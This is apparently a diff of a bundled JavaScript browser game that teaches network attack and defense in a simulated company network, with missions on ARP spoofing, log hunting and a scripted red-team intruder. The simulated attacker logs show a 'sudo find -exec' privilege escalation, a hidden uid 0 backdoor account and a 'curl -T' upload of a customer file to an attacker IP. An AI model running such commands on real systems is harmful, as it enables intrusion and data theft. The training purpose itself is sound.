+      const gw = w.addHost({ name: "gateway", ips: ["10.40.0.1", "198.51.100.1"], role: "Router", forward: true }), cam = w.addHost({ name: "kiosk", ip, gw: "10.40.0.1", forward: true, role: "Lobby kiosk" }), f2 = w.addHost({ name: "files", ip: "10.40.0.30", gw: "10.40.0.1", role: "File server", services: [web2("Files")] });
+      w.addHost({ name: "portal", ip: "198.51.100.10", gw: "198.51.100.1", dns: ["portal.tayri.lab"], role: "Web server", services: [web2("Portal")] });
+      this._mac = gw.nics[0].mac;
+      this._evil = cam.nics[0].mac;
+      w.spoof = { by: "kiosk", seg: "10.40.0", ips: ["10.40.0.1"] };
+      w.hosts.tayri.fs.put("/home/learner/inventory.csv", `device,ip,mac
+gateway,10.40.0.1,${this._mac}
+files,10.40.0.30,${f2.nics[0].mac}
+kiosk,${ip},${this._evil}
+`, { owner: "learner" });
+      w.every(3500, () => w.pkt({ src: ip, dst: "10.40.0.21", proto: "ARP", info: `Reply 10.40.0.1 is-at ${this._evil}` }));
+      return START;
+    },
+    audit(w) {
+      const t = w.trip(w.hosts.tayri, "198.51.100.10", 80);
+      return [[t.ok, "your machine still reaches the outside"], [!t.hops.some((h2) => h2.host.name === "kiosk"), "your traffic no longer passes through the stranger"], [!!w.hosts.tayri.arp["10.40.0.1"]?.perm && w.hosts.tayri.arp["10.40.0.1"].mac === this._mac, "the real gateway address is pinned, so new lies are ignored"]];
+    },
+    steps: [
+      { do: "Trace the way to `portal.tayri.lab`. The first hop should be your gateway, but something else is there. What is the **IP address** of that first hop?", hint: "traceroute portal.tayri.lab", ask: { accept() {
+        return this._bad;
+      }, why: "Everything you send passes through that machine first.", nope: "It is the address in brackets on line 1." } },
+      { do: "Contact both the gateway and that stranger once, then look at the MAC addresses your machine remembers. Two IP addresses share **one MAC address**. Which MAC is it?", hint: "ping -c 1 10.40.0.1   and   ping -c 1 STRANGER   then   ip neigh", ask: { accept() {
+        return this._evil;
+      }, why: "One network card is claiming to be two machines. That is the fingerprint of ARP spoofing.", nope: "Run ip neigh and find the lladdr value that appears twice." } },
+      { do: "Catch it lying. Watch the ARP packets for a few seconds: the stranger keeps claiming to be your gateway.", hint: "sudo tcpdump -n -c 2 arp", check: (p) => p.out(/Reply 10\.40\.0\.1 is-at/, /tcpdump/) },
+      { do: "Look up the **real** MAC address of the gateway in the equipment list.", hint: "cat inventory.csv", ask: { accept() {
+        return this._mac;
+      }, why: "That is not what your machine was told.", nope: 'It is the last value on the "gateway" line.' } },
+      { do: "Pin the right answer, so your machine stops asking and stops believing lies: a **permanent** entry for 10.40.0.1.", hint: "sudo ip neigh replace 10.40.0.1 lladdr REAL-MAC dev eth0 nud permanent", check: (p) => {
+        const a = p.host("tayri").arp["10.40.0.1"];
+        return !!a?.perm && a.mac === p._mission._mac;
+      } },
+      { do: "Trace the way once more. The stranger should be gone.", hint: "traceroute portal.tayri.lab", check: (p) => p.out(/\n 1  gateway/, /traceroute|tracepath/) },
+      submitStep("Check the result and submit the flag. On a large network, the switches do this job for everybody; the feature is called Dynamic ARP Inspection.", check2)
+    ]
+  }];
+
+  // src/missions/missions.js
   var MISSIONS = [];
   var add = (m2) => {
     MISSIONS.push(m2);
@@ -5442,7 +7535,14 @@ You will find the attacker's IP by their failed logins, confirm they eventually 
       { do: "See what they did after: search for privesc and for a new user being created (type:privesc  and  type:useradd).", hint: "They became root and added a hidden account called support.", check: (p) => p.marks.foundPost },
       { do: "Log into web01 as ops and block the attacker IP at the firewall.", hint: "ssh ops@web01, then: sudo ufw deny from 203.0.113.66 ; sudo ufw enable", check: (p) => p.banned("web01", "203.0.113.66") || p.host("web01")?.fw.rules.some((r) => r.from.includes("203.0.113.66") && r.act === "deny") },
       { do: "Read /root/incident-reward.txt on web01 and submit the flag.", hint: "sudo cat /root/incident-reward.txt", check: (p) => p.flags.size > 0 }
-    ]
+    ],
+    onLogQuery(q, res, p) {
+      if (/type:ssh_fail/.test(q) && res.alerts?.length) p.marks.foundBadIp = true;
+      if (/type:ssh_ok/.test(q) && res.hits.some((e) => e.ip === "203.0.113.66")) p.marks.foundBreach = true;
+      if (/type:privesc/.test(q) && res.hits.length) p.marks._priv = true;
+      if (/type:useradd/.test(q) && res.hits.length) p.marks._user = true;
+      p.marks.foundPost = p.marks._priv && p.marks._user;
+    }
   });
   add({
     id: "def-webfix",
@@ -5484,11 +7584,22 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
       { do: "Read /root/patched-flag.txt and submit the flag.", hint: "sudo cat /root/patched-flag.txt", check: (p) => p.flags.size > 0 }
     ]
   });
+  [...FOUNDATIONS, ...ATTACK, ...DEFENSE, ...NETBASICS, ...TRAFFIC, ...NETDEFENSE].forEach(add);
+  MISSIONS.sort((a, b) => a.level - b.level);
+  MISSIONS.forEach((m2) => m2.steps.forEach((s2, i) => {
+    if (s2.ask) s2.check = (p) => p.answered.has(i);
+  }));
   MISSIONS.forEach((m2) => {
-    const b = m2.build.bind(m2);
+    const b = m2.build.bind(m2), text = m2.steps.map((s2) => s2.do);
+    m2.steps.forEach((s2) => {
+      if (typeof s2.do === "function") s2.do = "";
+    });
     m2.build = (w) => {
       const r = b(w);
       w._mission = m2;
+      m2.steps.forEach((s2, i) => {
+        if (typeof text[i] === "function") s2.do = text[i].call(m2);
+      });
       return r;
     };
     m2.steps.forEach((s2) => {
@@ -5499,7 +7610,7 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
       };
     });
   });
-  var TRACKS = ["Foundations", "Attack", "Defense"];
+  var TRACKS = ["Foundations", "Networking Basics", "Traffic Analysis", "Attack", "Defense", "Network Defense"];
   var byId = (id) => MISSIONS.find((m2) => m2.id === id);
 
   // src/ui/browser.js
@@ -5981,7 +8092,7 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
   };
 
   // src/campaign/case.js
-  var KEY2 = "bp-campaign";
+  var KEY3 = "bp-campaign";
   var store2 = () => globalThis.localStorage;
   var INTRUDER = "203.0.113.66";
   var OLD = "10.10.10.77";
@@ -5989,17 +8100,17 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
   var DAY = 864e5;
   function loadCase() {
     try {
-      const c2 = JSON.parse(store2()?.getItem(KEY2) || "null");
+      const c2 = JSON.parse(store2()?.getItem(KEY3) || "null");
       return c2?.v === 1 ? c2 : null;
     } catch {
       return null;
     }
   }
   function saveCase(c2) {
-    store2()?.setItem(KEY2, JSON.stringify(c2));
+    store2()?.setItem(KEY3, JSON.stringify(c2));
   }
   function dropCase() {
-    store2()?.removeItem(KEY2);
+    store2()?.removeItem(KEY3);
   }
   async function newCase() {
     const simple = WORDS.filter((w2) => /^[a-z]+20\d\d$/.test(w2));
@@ -6100,7 +8211,7 @@ ${id}
     const me = seat === "learner" ? attacker(w) : soc(w);
     const opsAccess = ops ? { ops: { ...opsUser.ops, keys: [SOC_KEY, YOUR_KEY] } } : { ...opsUser };
     const implant = c2.choices.implant !== "pull" && !(scars && night?.closed?.implant);
-    const web = shopHost(w, {
+    const web3 = shopHost(w, {
       name: "web01",
       ips: ["10.10.10.20", "10.10.20.20"],
       users: { ...opsAccess, deploy: { pass: X.deployPw, groups: ["adm"], gecos: "Jonas, releases" } },
@@ -6164,7 +8275,7 @@ buyer wants them locked. pass is the shop one, a dash, then the hour as 4 digits
       }
     });
     files.fs.get("/home/mira").mode = 488;
-    const db = w.addHost({ name: "db01", ips: ["10.10.10.40"], role: "Database", services: [{ name: "ssh", passwords: "no" }, { name: "mysql", port: 3306, product: "MySQL", version: "8.0.35", bind: "127.0.0.1" }], users: { ...opsUser } });
+    const db2 = w.addHost({ name: "db01", ips: ["10.10.10.40"], role: "Database", services: [{ name: "ssh", passwords: "no" }, { name: "mysql", port: 3306, product: "MySQL", version: "8.0.35", bind: "127.0.0.1" }], users: { ...opsUser } });
     const old = w.addHost({
       name: "old01",
       ips: [OLD],
@@ -6199,64 +8310,64 @@ E.C.
     old.fs.get("/home/ecrane/.hush").owner = "ecrane";
     old.fs.get("/home/ecrane/.hush").mode = 448;
     delete w.dns.old01;
-    history(w, c2, { web, files, old });
+    history(w, c2, { web: web3, files, old });
     if (scars && night) {
       if (night.closed.deploy === "password-off") {
-        web.fs.put("/etc/ssh/sshd_config", web.fs.read("/etc/ssh/sshd_config").replace("PasswordAuthentication yes", "PasswordAuthentication no"));
-        web.startSvc("ssh");
+        web3.fs.put("/etc/ssh/sshd_config", web3.fs.read("/etc/ssh/sshd_config").replace("PasswordAuthentication yes", "PasswordAuthentication no"));
+        web3.startSvc("ssh");
       }
       if (night.closed.deploy === "locked") {
-        web.users.deploy.locked = true;
-        web.syncUsers();
+        web3.users.deploy.locked = true;
+        web3.syncUsers();
       }
       if (night.closed.deploy === "changed") {
-        web.users.deploy.pass = X.miraPw + "d";
-        web.syncUsers();
+        web3.users.deploy.pass = X.miraPw + "d";
+        web3.syncUsers();
       }
-      if (night.closed.deploy === "sudo") web.fs.put("/etc/sudoers", web.fs.read("/etc/sudoers").replace(/^deploy .*\n/m, ""));
+      if (night.closed.deploy === "sudo") web3.fs.put("/etc/sudoers", web3.fs.read("/etc/sudoers").replace(/^deploy .*\n/m, ""));
       if (night.lost.includes("web")) {
-        web.addUser("support", { uid: 0 });
-        w.log(web, "auth", "useradd[4410]: new user: name=support, uid=0", { ip: INTRUDER, user: "support", type: "useradd", sev: "high" });
+        web3.addUser("support", { uid: 0 });
+        w.log(web3, "auth", "useradd[4410]: new user: name=support, uid=0", { ip: INTRUDER, user: "support", type: "useradd", sev: "high" });
       }
     }
     unpackHome(c2, me, seat === "learner" ? "learner" : "analyst");
-    return { me, web, files, db, old, live() {
+    return { me, web: web3, files, db: db2, old, live() {
       detectors(w);
       customers(w);
     } };
   }
-  function history(w, c2, { web, files, old }) {
+  function history(w, c2, { web: web3, files, old }) {
     const ssh = (h2, user, ip, t, how) => w.log(h2, "auth", `sshd[${2e3 + t % 7e3}]: Accepted ${how} for ${user} from ${ip} port ${3e4 + t % 2e4} ssh2`, { ip, user, type: "ssh_ok", sev: "info", t });
     const rows2 = [];
     const at = (t, fn) => rows2.push([t, fn]);
     const first = nightAt(c2, 1) - 26 * 36e5;
     at(first, (t) => w.log(files, "sys", `vpn: session opened for ecrane from ${INTRUDER}, routed to ${OLD}`, { ip: INTRUDER, user: "ecrane", type: "vpn", sev: "info", t }));
-    for (let k = 0; k < 9; k++) at(first + 9e5 + k * 4e3, (t) => w.log(web, "auth", `sshd[1811]: Failed password for deploy from ${INTRUDER} port 40112 ssh2`, { ip: INTRUDER, user: "deploy", type: "ssh_fail", sev: "low", t }));
+    for (let k = 0; k < 9; k++) at(first + 9e5 + k * 4e3, (t) => w.log(web3, "auth", `sshd[1811]: Failed password for deploy from ${INTRUDER} port 40112 ssh2`, { ip: INTRUDER, user: "deploy", type: "ssh_fail", sev: "low", t }));
     for (let n = 1; n <= 8; n++) {
-      at(nightAt(c2, n), (t) => ssh(web, "deploy", INTRUDER, t, "password"));
+      at(nightAt(c2, n), (t) => ssh(web3, "deploy", INTRUDER, t, "password"));
       at(nightAt(c2, n, 140), (t) => ssh(files, "mira", OLD, t, "publickey"));
       const day = nightAt(c2, n) + 7.4 * 36e5;
-      at(day, (t) => ssh(web, "deploy", "10.10.20.42", t, "password"));
+      at(day, (t) => ssh(web3, "deploy", "10.10.20.42", t, "password"));
       if (n < 3 || n > 5) at(day + 15e5, (t) => ssh(files, "mira", "10.10.20.41", t, "publickey"));
-      if (c2.choices.implant === "watch") at(nightAt(c2, n, 65), (t) => w.log(web, "proc", `audit: EXECVE uid=0 a0="${SCRIPT}" reports to ${OLD}:22`, { user: "root", type: "beacon", sev: "med", t, ip: OLD }));
+      if (c2.choices.implant === "watch") at(nightAt(c2, n, 65), (t) => w.log(web3, "proc", `audit: EXECVE uid=0 a0="${SCRIPT}" reports to ${OLD}:22`, { user: "root", type: "beacon", sev: "med", t, ip: OLD }));
     }
     rows2.filter(([t]) => t < c2.start).sort((a, b) => a[0] - b[0]).forEach(([t, fn]) => fn(t));
     void old;
   }
 
   // src/campaign/night.js
-  function deployShut(web, c2) {
-    const u = web.users.deploy;
+  function deployShut(web3, c2) {
+    const u = web3.users.deploy;
     if (!u || u.locked || u.nologin) return "locked";
-    if (web.sshConf?.passwordauthentication === "no") return "password-off";
+    if (web3.sshConf?.passwordauthentication === "no") return "password-off";
     if (u.pass !== c2.facts.deployPw) return "changed";
-    if (!sudoRules(web, u).some((r) => r.cmds.some((q) => q === "ALL" || q.endsWith("/find")))) return "sudo";
-    if (!web.svc.ssh.active || !web.fwAllows("203.0.113.201", 22) || web.isolated) return "firewall";
+    if (!sudoRules(web3, u).some((r) => r.cmds.some((q) => q === "ALL" || q.endsWith("/find")))) return "sudo";
+    if (!web3.svc.ssh.active || !web3.fwAllows("203.0.113.201", 22) || web3.isolated) return "firewall";
     return null;
   }
-  var implantGone = (web) => !web.fs.read(IMPLANT).split("\n").some((l) => l[0] !== "#" && l.includes(SCRIPT)) || !web.fs.get(SCRIPT) || !web.fs.get("/root/.cache/id_sync");
+  var implantGone = (web3) => !web3.fs.read(IMPLANT).split("\n").some((l) => l[0] !== "#" && l.includes(SCRIPT)) || !web3.fs.get(SCRIPT) || !web3.fs.get("/root/.cache/id_sync");
   var keyShut = (files) => !files.users.mira || !!files.users.mira.nologin || !files.fs.read("/home/mira/.ssh/authorized_keys").includes(MIRA_KEY) || files.sshConf?.pubkeyauthentication === "no" || !files.svc.ssh.active || !files.fwAllows(OLD, 22) || !!files.isolated;
-  var shopUp = (web) => web.svc.nginx.active && !web.isolated && web.fwAllows("198.51.100.14", 80);
+  var shopUp = (web3) => web3.svc.nginx.active && !web3.isolated && web3.fwAllows("198.51.100.14", 80);
   var PREP = { beginner: 300, standard: 210, expert: 120 };
   var NinthNight = class {
     constructor(w, net, c2, { level = "standard", say = () => {
@@ -6317,26 +8428,26 @@ E.C.
       }
     }
     tick() {
-      const { w, web, files, c: c2 } = this, { deploy, implant, key } = this.ways;
+      const { w, web: web3, files, c: c2 } = this, { deploy, implant, key } = this.ways;
       this.watchShop(6);
       if (!deploy.done) {
-        if (deploy.pid && !web.procs.some((p) => p.pid === deploy.pid)) {
+        if (deploy.pid && !web3.procs.some((p) => p.pid === deploy.pid)) {
           deploy.pid = null;
           deploy.at = 0;
           this.say("You cut their session on web01. They are dialing back in.");
         }
-        const shut = deployShut(web, c2);
+        const shut = deployShut(web3, c2);
         if (shut && shut !== "sudo") {
-          if (shut !== "firewall" && web.fwAllows(this.ip, 22)) web.sshAuth("deploy", { pass: c2.facts.deployPw + (shut === "locked" ? "" : "!") }, this.ip);
+          if (shut !== "firewall" && web3.fwAllows(this.ip, 22)) web3.sshAuth("deploy", { pass: c2.facts.deployPw + (shut === "locked" ? "" : "!") }, this.ip);
           deploy.at = 0;
           this.blocked(deploy, "Jonas's account no longer opens web01 for them.");
-        } else if (!web.fwAllows(this.ip, 22)) {
+        } else if (!web3.fwAllows(this.ip, 22)) {
           if (this.hops-- > 0) {
             this.ip = `203.0.113.${rand(70, 240)}`;
             this.say(`You blocked their address. They came back as ${this.ip}. An address is cheap. Take away the way in.`);
           } else this.blocked(deploy, "They are out of addresses.");
         } else if (deploy.at === 0) {
-          const a = web.sshAuth("deploy", { pass: c2.facts.deployPw }, this.ip);
+          const a = web3.sshAuth("deploy", { pass: c2.facts.deployPw }, this.ip);
           if (a.ok) {
             deploy.pid = a.pid;
             deploy.at = 1;
@@ -6344,26 +8455,26 @@ E.C.
           }
         } else if (shut === "sudo") this.blocked(deploy, "They are in as deploy and cannot become root. The orders are out of their reach.");
         else if (deploy.at === 1) {
-          w.log(web, "proc", "audit: uid change 1001 -> 0 exe=/bin/bash", { type: "privesc", sev: "high", user: "deploy", ip: this.ip });
+          w.log(web3, "proc", "audit: uid change 1001 -> 0 exe=/bin/bash", { type: "privesc", sev: "high", user: "deploy", ip: this.ip });
           w.emit("priv", { host: "web01", user: "root" });
-          web._owned = true;
+          web3._owned = true;
           deploy.at = 2;
           this.say("They are root on web01. You have seconds. Kill the session or lose the orders.", "warn");
         } else {
-          web.addUser("support", { uid: 0 });
-          w.log(web, "auth", `useradd[4410]: new user: name=support, uid=0`, { ip: this.ip, user: "support", type: "useradd", sev: "high" });
+          web3.addUser("support", { uid: 0 });
+          w.log(web3, "auth", `useradd[4410]: new user: name=support, uid=0`, { ip: this.ip, user: "support", type: "useradd", sev: "high" });
           w.emit("user", { host: "web01", user: "support" });
           deploy.done = true;
           this.lose("web", "The ninth night of orders is gone, and they left an account behind on web01.");
         }
       }
       if (!implant.done) {
-        if (implantGone(web)) this.blocked(implant, "Their script on web01 never ran.");
+        if (implantGone(web3)) this.blocked(implant, "Their script on web01 never ran.");
         else if (keyShut(files)) {
-          w.log(web, "proc", `audit: EXECVE uid=0 a0="${SCRIPT}" exit=1`, { type: "beacon", sev: "med", user: "root", ip: OLD });
+          w.log(web3, "proc", `audit: EXECVE uid=0 a0="${SCRIPT}" exit=1`, { type: "beacon", sev: "med", user: "root", ip: OLD });
           this.blocked(implant, "Their script ran on web01, but files01 would not take the delivery.");
         } else if (implant.at++ < 2) {
-          w.log(web, "proc", `audit: EXECVE uid=0 a0="${SCRIPT}" reports to ${OLD}:22`, { type: "beacon", sev: "high", user: "root", ip: OLD });
+          w.log(web3, "proc", `audit: EXECVE uid=0 a0="${SCRIPT}" reports to ${OLD}:22`, { type: "beacon", sev: "high", user: "root", ip: OLD });
           this.say(implant.at === 1 ? "The script you left on web01 just woke up. It is packing the orders." : "It is about to send them.", "warn");
         } else {
           implant.done = true;
@@ -6644,7 +8755,7 @@ Closed by   jonas
         net.live();
         return { entry: { host: "soc", user: "analyst" }, net };
       },
-      onLog(q, r, p) {
+      onLogQuery(q, r, p) {
         const saw = (fn) => r.hits.some(fn);
         if (/203\.0\.113\.66|ssh_ok/.test(q) && saw((e) => e.ip === INTRUDER && e.type === "ssh_ok")) p.marks.intruder = true;
         if (/mira|10\.10\.10\.77/.test(q) && saw((e) => e.ip === OLD && e.user === "mira")) p.marks.mira = true;
@@ -6873,12 +8984,12 @@ You know whose machine this was, and you have already cracked one of the intrude
           }
         });
         ch.finds.forEach((f2) => {
-          let ok = false;
+          let ok2 = false;
           try {
-            ok = f2.check(s2.progress);
+            ok2 = f2.check(s2.progress);
           } catch {
           }
-          if (ok && !found.has(f2.id)) {
+          if (ok2 && !found.has(f2.id)) {
             found.add(f2.id);
             wm2.toast(`<b>Evidence:</b> ${EVIDENCE[f2.id].name}`, "good");
           }
@@ -7067,7 +9178,7 @@ TODO: stop leaving passwords.old world-readable in /srv/share
 `, owner: "mira" }, "/root/root.txt": { c: `${F("files-root")}
 `, owner: "root", mode: 384 } }
     });
-    const db = w.addHost({
+    const db2 = w.addHost({
       name: "db01",
       ips: ["10.10.10.40"],
       role: "Database",
@@ -7099,7 +9210,7 @@ TODO: stop leaving passwords.old world-readable in /srv/share
   function buildLive({ speed = 1 } = {}) {
     const w = newWorld({ speed });
     const con = soc(w);
-    const web = shopHost(w, {
+    const web3 = shopHost(w, {
       name: "web01",
       ips: ["10.10.10.20", "10.10.20.20"],
       dns: ["shop.tayri.lab"],
@@ -7112,7 +9223,7 @@ TODO: stop leaving passwords.old world-readable in /srv/share
     detectors(w);
     customers(w);
     void con;
-    return { w, web, entry: { host: "soc", user: "analyst" } };
+    return { w, web: web3, entry: { host: "soc", user: "analyst" } };
   }
   var STAGES = [
     { key: "recon", say: "An outside host is scanning the network.", weight: 0 },
@@ -7123,9 +9234,9 @@ TODO: stop leaving passwords.old world-readable in /srv/share
     { key: "exfil", say: "They are copying the customer card file off the host.", weight: 4 }
   ];
   var RedTeam = class {
-    constructor(w, web, { onNarrate, onEnd, pace = 1 } = {}) {
+    constructor(w, web3, { onNarrate, onEnd, pace = 1 } = {}) {
       this.w = w;
-      this.web = web;
+      this.web = web3;
       this.ip = "203.0.113.66";
       this.stage = 0;
       this.onNarrate = onNarrate || (() => {
@@ -7172,8 +9283,8 @@ TODO: stop leaving passwords.old world-readable in /srv/share
       }
     }
     async tick() {
-      const web = this.web, w = this.w;
-      if (web.isolated) {
+      const web3 = this.web, w = this.w;
+      if (web3.isolated) {
         if (this.rooted) {
           this.narrate("iso", "The attacker lost their connection \u2014 the host is isolated.");
         }
@@ -7192,13 +9303,13 @@ TODO: stop leaving passwords.old world-readable in /srv/share
       const s2 = STAGES[Math.min(this.stage, STAGES.length - 1)];
       switch (s2.key) {
         case "recon": {
-          w.log(web, "fw", `kernel: [UFW AUDIT] IN=eth0 SRC=${this.ip} DST=10.10.10.20 PROTO=TCP SYN probes=1000`, { ip: this.ip, type: "scan", sev: "low" });
+          w.log(web3, "fw", `kernel: [UFW AUDIT] IN=eth0 SRC=${this.ip} DST=10.10.10.20 PROTO=TCP SYN probes=1000`, { ip: this.ip, type: "scan", sev: "low" });
           this.narrate("recon", s2.say);
           this.stage++;
           break;
         }
         case "brute": {
-          for (let i = 0; i < 6; i++) web.sshAuth("deploy", { pass: "x" + i }, this.ip);
+          for (let i = 0; i < 6; i++) web3.sshAuth("deploy", { pass: "x" + i }, this.ip);
           this.narrate("brute", s2.say);
           if (!this.sshGuessable() || this.blockedAtNetwork()) {
             if (++this.stall > 5) {
@@ -7220,7 +9331,7 @@ TODO: stop leaving passwords.old world-readable in /srv/share
             this.stage = 1;
             return;
           }
-          const a = web.sshAuth("deploy", { pass: "dragon2025" }, this.ip);
+          const a = web3.sshAuth("deploy", { pass: "dragon2025" }, this.ip);
           if (!a.ok) {
             this.stage = 1;
             return;
@@ -7232,31 +9343,31 @@ TODO: stop leaving passwords.old world-readable in /srv/share
           break;
         }
         case "privesc": {
-          if (!web.procs.some((p) => p.pid === this.sessionPid) || web.isolated) {
+          if (!web3.procs.some((p) => p.pid === this.sessionPid) || web3.isolated) {
             this.narrate("lost", "The attacker session was cut.");
             return this.lost();
           }
-          await w.run(web, "deploy", "sudo find /tmp -maxdepth 0 -exec whoami \\;");
-          w.log(web, "proc", `audit: uid change 1000 -> 0 exe=/bin/bash`, { type: "privesc", sev: "high", user: "deploy", ip: this.ip });
-          w.emit("priv", { host: web.name, user: "root" });
+          await w.run(web3, "deploy", "sudo find /tmp -maxdepth 0 -exec whoami \\;");
+          w.log(web3, "proc", `audit: uid change 1000 -> 0 exe=/bin/bash`, { type: "privesc", sev: "high", user: "deploy", ip: this.ip });
+          w.emit("priv", { host: web3.name, user: "root" });
           this.rooted = true;
           this.narrate("privesc", s2.say);
           this.stage++;
           break;
         }
         case "persist": {
-          if (web.isolated) return this.lost();
-          web.addUser("support", { uid: 0 });
-          w.log(web, "auth", `useradd[${rand(4e3, 4999)}]: new user: name=support, uid=0`, { ip: this.ip, user: "support", type: "useradd", sev: "high" });
-          w.emit("user", { host: web.name, user: "support" });
+          if (web3.isolated) return this.lost();
+          web3.addUser("support", { uid: 0 });
+          w.log(web3, "auth", `useradd[${rand(4e3, 4999)}]: new user: name=support, uid=0`, { ip: this.ip, user: "support", type: "useradd", sev: "high" });
+          w.emit("user", { host: web3.name, user: "support" });
           this.narrate("persist", s2.say);
           this.stage++;
           break;
         }
         case "exfil": {
-          if (web.isolated) return this.lost();
-          w.log(web, "proc", `audit: EXECVE uid=0 a0="curl" a1="-T" a2="/srv/customers.csv" dest=${this.ip}:443`, { type: "exfil", sev: "crit", user: "root", ip: this.ip });
-          w.emit("exfil", { host: web.name, file: "/srv/customers.csv" });
+          if (web3.isolated) return this.lost();
+          w.log(web3, "proc", `audit: EXECVE uid=0 a0="curl" a1="-T" a2="/srv/customers.csv" dest=${this.ip}:443`, { type: "exfil", sev: "crit", user: "root", ip: this.ip });
+          w.emit("exfil", { host: web3.name, file: "/srv/customers.csv" });
           this.objective = true;
           this.alive = false;
           return this.onEnd({ win: false, reason: "The attacker copied the customer card file off the host. Objective reached \u2014 they win this round." });
@@ -7272,8 +9383,8 @@ TODO: stop leaving passwords.old world-readable in /srv/share
   };
 
   // src/ui/tour.js
-  var KEY3 = "bp-tour";
-  var tourSeen = () => !!localStorage.getItem(KEY3);
+  var KEY4 = "bp-tour";
+  var tourSeen = () => !!localStorage.getItem(KEY4);
   var kbd = (...k) => k.map((x) => `<kbd>${x}</kbd>`).join(" + ");
   var code = (c2) => `<code>${c2}</code>`;
   var list = (a) => a.length < 2 ? a.join("") : `${a.slice(0, -1).join(", ")} and ${a.at(-1)}`;
@@ -7300,7 +9411,7 @@ TODO: stop leaving passwords.old world-readable in /srv/share
     active = new Tour(api);
   }
   function finish(api, all) {
-    localStorage.setItem(KEY3, all ? "done" : "skipped");
+    localStorage.setItem(KEY4, all ? "done" : "skipped");
     api.wm.gate = null;
     active = null;
     if (!all && api.session()?.kind !== "mission") api.home();
@@ -7446,9 +9557,9 @@ TODO: stop leaving passwords.old world-readable in /srv/share
       this.wm.gate = (a) => {
         const s2 = this.cur;
         if (!s2) return false;
-        const ok = (s2.allow || []).includes(a);
-        if (!ok && a.startsWith("run:")) this.nudge();
-        return ok;
+        const ok2 = (s2.allow || []).includes(a);
+        if (!ok2 && a.startsWith("run:")) this.nudge();
+        return ok2;
       };
       this.knight = new Knight({ width: 330 });
       this.dims = [0, 1, 2, 3].map(() => h("div", { class: "td" }));
@@ -7672,19 +9783,8 @@ TODO: stop leaving passwords.old world-readable in /srv/share
       wm.open(AlertApp(session, wm), { ws: 1, tag: "alerts" });
     }
     wm.open(MapApp(session, wm), { ws: 2, tag: "map" });
-    if (m2.id === "def-hunt") {
-      session.onLogQuery = (q, res) => {
-        const p = session.progress;
-        if (/type:ssh_fail/.test(q) && res.alerts?.length) p.marks.foundBadIp = true;
-        if (/type:ssh_ok/.test(q) && res.hits.some((e) => e.ip === "203.0.113.66")) p.marks.foundBreach = true;
-        if (/type:privesc/.test(q) && res.hits.length) p.marks._priv = true;
-        if (/type:useradd/.test(q) && res.hits.length) p.marks._user = true;
-        p.marks.foundPost = p.marks._priv && p.marks._user;
-        session.onCheck?.();
-      };
-    }
-    if (m2.onLog) session.onLogQuery = (q, res) => {
-      m2.onLog(q, res, session.progress);
+    if (m2.onLogQuery) session.onLogQuery = (q, res) => {
+      m2.onLogQuery(q, res, session.progress);
       session.onCheck?.();
       session.w.emit("query");
     };
@@ -7706,8 +9806,8 @@ TODO: stop leaving passwords.old world-readable in /srv/share
     clearAll();
     const sb = buildSandbox();
     session = new Session({ w: sb.w, entry: sb.entry, targets: sb.targets, flags: sb.flags, kind: "sandbox" });
-    session.onFlag = (v, ok) => {
-      if (ok) wm.toast(`<b>Flag captured</b> \u2014 ${session.flagsFound.size}/${session.targets.length}`, "good");
+    session.onFlag = (v, ok2) => {
+      if (ok2) wm.toast(`<b>Flag captured</b> \u2014 ${session.flagsFound.size}/${session.targets.length}`, "good");
       if (session.flagsFound.size === session.targets.length) wm.toast("<b>All flags captured \u2014 TAyriBox cleared!</b>", "good");
     };
     newTerm(0);
